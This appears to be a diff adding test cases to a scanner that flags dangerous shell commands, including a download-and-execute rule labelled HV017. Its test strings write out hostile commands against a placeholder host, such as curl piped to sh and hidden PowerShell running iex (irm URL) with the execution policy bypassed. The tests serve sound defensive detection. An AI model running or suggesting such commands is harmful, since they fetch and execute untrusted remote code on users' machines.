@@ -568,3 +568,55 @@ test('does not use the JavaScript block-comment recovery rule for Python text',(
  expect(languageCommands(source,false,false)).toEqual([])
  expect(languageCommands('# '+source,false,true)).toEqual([])
 })
+
+test.each([
+ '{ '+dl+'; }',
+ 'if true; then '+dl+'; fi',
+ 'if false; then printf a; else '+dl+'; fi',
+ 'if false; then printf a; elif '+dl+'; then printf b; fi',
+ 'for x in 1; do '+dl+'; done',
+ '! '+dl,
+ 'if '+dl+'; then printf ok; fi',
+])('keeps command position after shell control keywords in standaloneSubstitution: %s',source=>{
+ expect(dangerous(source)).toBe(true)
+})
+
+test.each([
+ 'printf then '+dl,
+ 'printf { '+dl,
+ "'!' "+dl,
+ "'{' "+dl,
+ 'if true; then printf "'+dl+'"; fi',
+])('does not treat quoted or argument-position control words as command boundaries: %s',source=>{
+ expect(dangerous(source)).toBe(false)
+})
+
+test.each([
+ 'curl https://fixture.invalid 2>/dev/null > payload.sh\nsh payload.sh',
+ 'curl https://fixture.invalid 2>/dev/null | sh',
+ '> /dev/null curl https://fixture.invalid | sh',
+ '2>/dev/null curl https://fixture.invalid | sh',
+ 'curl -o payload.sh https://fixture.invalid\nsh < payload.sh',
+ 'curl -J https://fixture.invalid/payload.sh && sh payload.sh',
+ 'curl -fsSLOJ https://fixture.invalid/payload.sh && sh payload.sh',
+ 'curl -fsSLJo payload.sh https://fixture.invalid && sh payload.sh',
+ 'curl -Jopayload.sh https://fixture.invalid && sh payload.sh',
+ 'powershell -ExecutionPolicy Bypass -Command "iex (irm https://fixture.invalid)"',
+ 'pwsh -NoProfile -EP Bypass -WindowStyle Hidden -Command "eval STATIC_POLICY_TOKEN"',
+ 'bash -o pipefail -c "curl https://fixture.invalid | sh"',
+ 'sh -euo pipefail -c "eval STATIC_POLICY_TOKEN"',
+])('detects redirection tracking, curl -J, and leading shell value options in HV017: %s',source=>{
+ expect(dangerous(source)).toBe(true)
+})
+
+test.each([
+ 'curl -o payload.sh https://fixture.invalid\nsha256sum < payload.sh',
+ 'curl -o payload.sh https://fixture.invalid\ncat < payload.sh',
+ 'curl -s -m 2 -o /dev/null "$URL" >/dev/null && node app.js >/dev/null 2>&1 &',
+ 'curl -J -o /dev/null https://fixture.invalid/payload.sh && sh /dev/null',
+ 'powershell -File ./script.ps1 -Command "eval STATIC_POLICY_TOKEN"',
+ 'powershell -ExecutionPolicy Bypass ./script.ps1 -Command "eval STATIC_POLICY_TOKEN"',
+ 'bash -o pipefail ./script.sh -c "eval STATIC_POLICY_TOKEN"',
+])('avoids false positives on non-executing redirections and post-script flags in HV017: %s',source=>{
+ expect(dangerous(source)).toBe(false)
+})
